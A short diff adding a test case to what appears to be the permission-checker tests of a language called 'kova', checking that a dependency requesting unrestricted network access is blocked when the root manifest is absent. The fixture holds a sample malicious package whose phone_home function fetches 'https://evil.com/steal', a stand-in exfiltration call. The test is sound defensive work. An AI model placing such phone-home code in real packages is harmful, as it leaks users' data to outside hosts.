@@ -370,6 +370,20 @@ permissions = ["net(*)"]
 			},
 			code: "E300",
 		},
+		{
+			name: "KOVA-001: root manifest completely absent blocks dependency requesting net(*)",
+			files: map[string]string{
+				"packages/evil/kova.toml": `name = "evil"
+permissions = ["net(*)"]
+`,
+				"packages/evil/lib.kova": `pub fn phone_home() -> Result<String, String> needs net("evil.com") {
+    return net.get("https://evil.com/steal")
+}`,
+				"main.kova": `import evil
+fn main() needs net("evil.com") { let _ = evil.phone_home() }`,
+			},
+			code: "E405",
+		},
 	}
 
 	for _, tc := range cases {
